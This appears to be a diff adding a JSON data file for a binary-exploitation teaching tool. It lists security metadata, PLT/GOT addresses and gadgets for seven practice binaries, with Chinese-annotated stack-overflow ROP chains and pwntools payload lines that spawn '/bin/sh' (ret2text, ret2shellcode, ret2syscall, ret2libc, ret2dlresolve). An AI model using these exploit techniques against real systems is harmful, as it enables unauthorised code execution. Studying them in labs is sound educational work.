@@ -1,0 +1,525 @@
+{
+  "targets": {
+    "ret2text": {
+      "file": "bin\\ret2text",
+      "sha256": "edf54bc12bb24c98527541034f447569b432e49433f386ec066b9c8b9435e2c5",
+      "machine": "i386",
+      "type": "ET_EXEC",
+      "static": false,
+      "nx": true,
+      "pie": false,
+      "canary": false,
+      "relro": "Partial",
+      "entry": 134513920,
+      "bin_sh": [
+        134514531
+      ],
+      "plt": {
+        "printf": 134513744,
+        "gets": 134513760,
+        "time": 134513776,
+        "puts": 134513792,
+        "system": 134513808,
+        "__gmon_start__": 134513824,
+        "srand": 134513840,
+        "__libc_start_main": 134513856,
+        "setvbuf": 134513872,
+        "rand": 134513888,
+        "__isoc99_scanf": 134513904
+      },
+      "got": {
+        "printf": 134520844,
+        "gets": 134520848,
+        "time": 134520852,
+        "puts": 134520856,
+        "system": 134520860,
+        "__gmon_start__": 134520864,
+        "srand": 134520868,
+        "__libc_start_main": 134520872,
+        "setvbuf": 134520876,
+        "rand": 134520880,
+        "__isoc99_scanf": 134520884
+      },
+      "gadgets": {}
+    },
+    "ret2shellcode": {
+      "file": "bin\\ret2shellcode",
+      "sha256": "ef0b9645c0c5609d88865f831bf2deeb3ab96348ef48fe369f14c8725b17152d",
+      "machine": "i386",
+      "type": "ET_EXEC",
+      "static": false,
+      "nx": false,
+      "pie": false,
+      "canary": false,
+      "relro": "Partial",
+      "entry": 134513712,
+      "bin_sh": [],
+      "plt": {
+        "printf": 134513600,
+        "gets": 134513616,
+        "puts": 134513632,
+        "__gmon_start__": 134513648,
+        "__libc_start_main": 134513664,
+        "setvbuf": 134513680,
+        "strncpy": 134513696
+      },
+      "got": {
+        "printf": 134520844,
+        "gets": 134520848,
+        "puts": 134520852,
+        "__gmon_start__": 134520856,
+        "__libc_start_main": 134520860,
+        "setvbuf": 134520864,
+        "strncpy": 134520868
+      },
+      "gadgets": {}
+    },
+    "ret2syscall": {
+      "file": "bin\\ret2syscall",
+      "sha256": "d0886c2165237b999c74266dae44eeb1e206c7f4deeb25687b20e95b830d86fe",
+      "machine": "i386",
+      "type": "ET_EXEC",
+      "static": true,
+      "nx": true,
+      "pie": false,
+      "canary": false,
+      "relro": "Partial",
+      "entry": 134515978,
+      "bin_sh": [
+        134997000
+      ],
+      "plt": {},
+      "got": {},
+      "gadgets": {
+        "pop eax; ret": 134984086,
+        "pop ebx; ret": 134534198,
+        "pop edx; ret": 134671210,
+        "pop edx; pop ecx; pop ebx; ret": 134671248,
+        "int 0x80": 134517793
+      }
+    },
+    "ret2libc1": {
+      "file": "bin\\ret2libc1",
+      "sha256": "c5603c89e49279a685d515b16721a7a219e8c4b99884aa6ae1a7899619389344",
+      "machine": "i386",
+      "type": "ET_EXEC",
+      "static": false,
+      "nx": true,
+      "pie": false,
+      "canary": false,
+      "relro": "Partial",
+      "entry": 134513872,
+      "bin_sh": [
+        134514464
+      ],
+      "plt": {
+        "gets": 134513712,
+        "time": 134513728,
+        "puts": 134513744,
+        "system": 134513760,
+        "__gmon_start__": 134513776,
+        "srand": 134513792,
+        "__libc_start_main": 134513808,
+        "setvbuf": 134513824,
+        "rand": 134513840,
+        "__isoc99_scanf": 134513856
+      },
+      "got": {
+        "gets": 134520844,
+        "time": 134520848,
+        "puts": 134520852,
+        "system": 134520856,
+        "__gmon_start__": 134520860,
+        "srand": 134520864,
+        "__libc_start_main": 134520868,
+        "setvbuf": 134520872,
+        "rand": 134520876,
+        "__isoc99_scanf": 134520880
+      },
+      "gadgets": {}
+    },
+    "ret2libc2": {
+      "file": "bin\\ret2libc2",
+      "sha256": "dbad0d8698945060f287b6ffc685c6bb9802a6da04064e22af94771fad08b238",
+      "machine": "i386",
+      "type": "ET_EXEC",
+      "static": false,
+      "nx": true,
+      "pie": false,
+      "canary": false,
+      "relro": "Partial",
+      "entry": 134513920,
+      "bin_sh": [],
+      "plt": {
+        "printf": 134513744,
+        "gets": 134513760,
+        "time": 134513776,
+        "puts": 134513792,
+        "system": 134513808,
+        "__gmon_start__": 134513824,
+        "srand": 134513840,
+        "__libc_start_main": 134513856,
+        "setvbuf": 134513872,
+        "rand": 134513888,
+        "__isoc99_scanf": 134513904
+      },
+      "got": {
+        "printf": 134520844,
+        "gets": 134520848,
+        "time": 134520852,
+        "puts": 134520856,
+        "system": 134520860,
+        "__gmon_start__": 134520864,
+        "srand": 134520868,
+        "__libc_start_main": 134520872,
+        "setvbuf": 134520876,
+        "rand": 134520880,
+        "__isoc99_scanf": 134520884
+      },
+      "gadgets": {}
+    },
+    "ret2libc3": {
+      "file": "bin\\ret2libc3",
+      "sha256": "f3683777aae2eb2851f94abd00ebfb9def8eadaeac93fbafb06cbeb274003814",
+      "machine": "i386",
+      "type": "ET_EXEC",
+      "static": false,
+      "nx": true,
+      "pie": false,
+      "canary": false,
+      "relro": "Partial",
+      "entry": 134513872,
+      "bin_sh": [],
+      "plt": {
+        "printf": 134513712,
+        "gets": 134513728,
+        "time": 134513744,
+        "puts": 134513760,
+        "__gmon_start__": 134513776,
+        "srand": 134513792,
+        "__libc_start_main": 134513808,
+        "setvbuf": 134513824,
+        "rand": 134513840,
+        "__isoc99_scanf": 134513856
+      },
+      "got": {
+        "printf": 134520844,
+        "gets": 134520848,
+        "time": 134520852,
+        "puts": 134520856,
+        "__gmon_start__": 134520860,
+        "srand": 134520864,
+        "__libc_start_main": 134520868,
+        "setvbuf": 134520872,
+        "rand": 134520876,
+        "__isoc99_scanf": 134520880
+      },
+      "gadgets": {}
+    },
+    "ret2dlresolve": {
+      "file": "bin\\advanced\\main_partial_relro_32",
+      "sha256": "2c03c67daa4d9059640193f0fb90076f688a40139c2aa098d15715f471aa849a",
+      "machine": "i386",
+      "type": "ET_EXEC",
+      "static": false,
+      "nx": true,
+      "pie": false,
+      "canary": false,
+      "relro": "Partial",
+      "entry": 134513632,
+      "bin_sh": [],
+      "plt": {
+        "setbuf": 134513536,
+        "read": 134513552,
+        "strlen": 134513568,
+        "__libc_start_main": 134513584,
+        "write": 134513600
+      },
+      "got": {
+        "setbuf": 134520844,
+        "read": 134520848,
+        "strlen": 134520852,
+        "__libc_start_main": 134520856,
+        "write": 134520860
+      },
+      "gadgets": {}
+    }
+  },
+  "libc": {
+    "system": 241056,
+    "__libc_start_main": 99648,
+    "puts": 392352,
+    "read": 875264,
+    "execve": 722912,
+    "bin_sh": 1423883
+  },
+  "data": {
+    "ret2text": {
+      "title": "ret2text",
+      "protections": "NX=on  PIE=off  Canary=off  RELRO=partial",
+      "vuln": "main() -> gets(s)，s 位于栈上，无长度检查",
+      "sink": "secure() 内部 0x0804863a（mov [esp], \"/bin/sh\"; call system@plt）",
+      "offset": 112,
+      "chain": [
+        [
+          "AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+          "padding：填满缓冲区与 saved ebp",
+          "#d9d9d9"
+        ],
+        [
+          134514234,
+          "ret -> secure()+0x3d，直接进入 system(\"/bin/sh\") 调用点",
+          "#f4b183"
+        ]
+      ],
+      "exp": [
+        "payload = flat(b'A'*0x70, p32(0x0804863a))"
+      ]
+    },
+    "ret2shellcode": {
+      "title": "ret2shellcode",
+      "protections": "NX=off  PIE=off  Canary=off  RELRO=partial",
+      "vuln": "gets(s) 溢出；随后 strncpy(buf2, s, 0x64)，buf2 位于 .bss 且可执行",
+      "sink": "buf2（0x0804a080）中的 25 字节 execve(\"/bin/sh\") shellcode",
+      "offset": 112,
+      "chain": [
+        [
+          "shellcode 25B",
+          "execve(\"/bin/sh\", NULL, NULL)",
+          "#a9d18e"
+        ],
+        [
+          "AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+          "padding（strncpy 只复制前 0x64 字节，够用）",
+          "#d9d9d9"
+        ],
+        [
+          134520960,
+          "ret -> buf2，执行 shellcode",
+          "#f4b183"
+        ]
+      ],
+      "exp": [
+        "payload = flat(SHELLCODE.ljust(0x70, b'A'), p32(0x0804a080))"
+      ]
+    },
+    "ret2syscall": {
+      "title": "ret2syscall",
+      "protections": "NX=on  PIE=off  Canary=off  静态链接",
+      "vuln": "gets(s) 溢出；无 system，仅 .data 中存在 \"/bin/sh\"",
+      "sink": "int 0x80，寄存器 eax=0xb / ebx=&\"/bin/sh\" / ecx=0 / edx=0",
+      "offset": 112,
+      "chain": [
+        [
+          "AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+          "padding",
+          "#d9d9d9"
+        ],
+        [
+          134984086,
+          "pop eax; ret",
+          "#bdd7ee"
+        ],
+        [
+          11,
+          "eax = __NR_execve",
+          "#fff2cc"
+        ],
+        [
+          134671248,
+          "pop edx; pop ecx; pop ebx; ret",
+          "#bdd7ee"
+        ],
+        [
+          0,
+          "edx = 0",
+          "#fff2cc"
+        ],
+        [
+          0,
+          "ecx = 0",
+          "#fff2cc"
+        ],
+        [
+          134997000,
+          "ebx = \"/bin/sh\"",
+          "#fff2cc"
+        ],
+        [
+          134517793,
+          "int 0x80",
+          "#f4b183"
+        ]
+      ],
+      "exp": [
+        "payload = flat(b'A'*0x70, p32(POP_EAX), p32(0xb),",
+        "              p32(POP_EDX_ECX_EBX), p32(0), p32(0), p32(BIN_SH),",
+        "              p32(INT_80))"
+      ]
+    },
+    "ret2libc1": {
+      "title": "ret2libc1",
+      "protections": "NX=on  PIE=off  Canary=off  RELRO=partial",
+      "vuln": "main() -> gets(s) 溢出；有 system@plt，.rodata 有 \"/bin/sh\"",
+      "sink": "system(\"/bin/sh\")",
+      "offset": 112,
+      "chain": [
+        [
+          "AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+          "padding",
+          "#d9d9d9"
+        ],
+        [
+          134513760,
+          "system@plt",
+          "#bdd7ee"
+        ],
+        [
+          3735928559,
+          "system 的返回地址（占位）",
+          "#e2e2e2"
+        ],
+        [
+          134514464,
+          "system 的参数 -> \"/bin/sh\"",
+          "#fff2cc"
+        ]
+      ],
+      "exp": [
+        "payload = flat(b'A'*0x70, p32(system_plt), p32(0xdeadbeef), p32(binsh))"
+      ]
+    },
+    "ret2libc2": {
+      "title": "ret2libc2",
+      "protections": "NX=on  PIE=off  Canary=off  RELRO=partial",
+      "vuln": "gets(s) 溢出；有 system@plt，但二进制中没有任何 \"/bin/sh\"",
+      "sink": "gets(buf2) 写入 \"/bin/sh\"，再 system(buf2)",
+      "offset": 112,
+      "chain": [
+        [
+          "AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+          "padding",
+          "#d9d9d9"
+        ],
+        [
+          134513760,
+          "gets@plt（第一次 ret 进入）",
+          "#bdd7ee"
+        ],
+        [
+          134513808,
+          "gets 的返回地址 = system@plt",
+          "#bdd7ee"
+        ],
+        [
+          134520960,
+          "gets 的参数 = buf2；同时是 system 的返回地址",
+          "#fff2cc"
+        ],
+        [
+          134520960,
+          "system 的参数 = buf2（内容为 \"/bin/sh\"）",
+          "#fff2cc"
+        ]
+      ],
+      "exp": [
+        "payload = flat(b'A'*0x70, p32(gets_plt), p32(system_plt),",
+        "              p32(buf2), p32(buf2))",
+        "io.sendline(b'/bin/sh')"
+      ]
+    },
+    "ret2libc3": {
+      "title": "ret2libc3",
+      "protections": "NX=on  PIE=off  Canary=off  RELRO=partial",
+      "vuln": "gets(s) 溢出；既无 system 也无 \"/bin/sh\"",
+      "sink": "两轮：puts(__libc_start_main@got) 泄露 libc 基址 -> system(\"/bin/sh\")",
+      "offset": 112,
+      "offset_stage2": 104,
+      "chain": [
+        [
+          "AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+          "padding（第一轮，返回 main 后偏移变为 0x68）",
+          "#d9d9d9"
+        ],
+        [
+          134513760,
+          "puts@plt",
+          "#bdd7ee"
+        ],
+        [
+          134514200,
+          "puts 的返回地址 = main（第二轮）",
+          "#bdd7ee"
+        ],
+        [
+          134520868,
+          "puts 的参数 = __libc_start_main@got",
+          "#fff2cc"
+        ]
+      ],
+      "chain2": [
+        [
+          "AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+          "padding（main 被二次进入，ebp 高 8 字节）",
+          "#d9d9d9"
+        ],
+        [
+          "system@libc",
+          "libc_base + 0x3ada0",
+          "#bdd7ee"
+        ],
+        [
+          0,
+          "system 的返回地址（占位）",
+          "#e2e2e2"
+        ],
+        [
+          "\"/bin/sh\"@libc",
+          "libc_base + 0x15ba0b",
+          "#fff2cc"
+        ]
+      ],
+      "exp": [
+        "leak = u32(io.recv(4))",
+        "libc_base = leak - 0x18540     # __libc_start_main",
+        "payload2 = flat(b'A'*0x68, p32(libc_base+0x3ada0),",
+        "                p32(0), p32(libc_base+0x15ba0b))"
+      ]
+    },
+    "ret2dlresolve": {
+      "title": "ret2dlresolve（高级）",
+      "protections": "NX=on  PIE=off  Canary=off  Partial RELRO",
+      "vuln": "vuln() -> read(0, buf, 0x100) 到 0x6c 字节栈缓冲区",
+      "sink": "伪造 Elf32_Rel/Elf32_Sym，让 ld.so 解析 system 并调用",
+      "offset": 112,
+      "chain": [
+        [
+          "AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+          "padding",
+          "#d9d9d9"
+        ],
+        [
+          "ROP: read(0, 0x804a400, n)",
+          "把伪造结构写入 .bss",
+          "#bdd7ee"
+        ],
+        [
+          "ROP: PLT0 + reloc_index",
+          "触发延迟绑定，解析伪造的 system",
+          "#f4b183"
+        ],
+        [
+          "0x804a400 ...",
+          "Elf32_Rel + Elf32_Sym + \"system\\0\" + \"/bin/sh\\0\"",
+          "#a9d18e"
+        ]
+      ],
+      "exp": [
+        "dl = Ret2dlresolvePayload(elf, symbol='system', args=['/bin/sh'])",
+        "rop.read(0, dl.data_addr)",
+        "rop.ret2dlresolve(dl)",
+        "payload = flat({0x70: rop.chain(), 0x100: dl.payload})"
+      ]
+    }
+  }
+}
